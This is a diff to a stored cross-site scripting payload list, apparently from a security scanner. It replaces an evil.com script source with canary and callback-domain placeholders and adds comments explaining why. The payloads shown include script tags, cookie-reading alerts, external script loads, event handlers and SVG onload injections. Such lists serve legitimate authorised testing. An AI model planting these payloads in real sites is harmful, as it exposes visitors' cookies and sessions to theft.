@@ -1,11 +1,15 @@
 # Stored XSS Payloads
 # Designed for persistent contexts (comments, profiles, messages, forms)
+# {{CANARY}} = unique canary token
+# {{OAST}} = the --oast-domain callback domain, or fastxss.invalid without one.
+# A stored payload can load in a real visitor's browser long after the scan,
+# so never name a real domain here: use {{CANARY}}.{{OAST}} for any host.
 
 # === Basic Tags ===
 <script>alert('{{CANARY}}')</script>
 <script>alert(document.domain)</script>
 <script>alert(document.cookie)</script>
-<script src=//evil.com></script>
+<script src=//{{CANARY}}.{{OAST}}></script>
 
 # === Event Handlers ===
 <img src=x onerror=alert('{{CANARY}}')>
@@ -49,6 +53,7 @@
 <img src=x onerror=alert('{{CANARY}}')>
 
 # === SVG File Upload XSS ===
+# The xmlns value is the SVG namespace name, which browsers never fetch.
 <svg xmlns="http://www.w3.org/2000/svg" onload="alert('{{CANARY}}')"/>
 <svg><script>alert('{{CANARY}}')</script></svg>
 
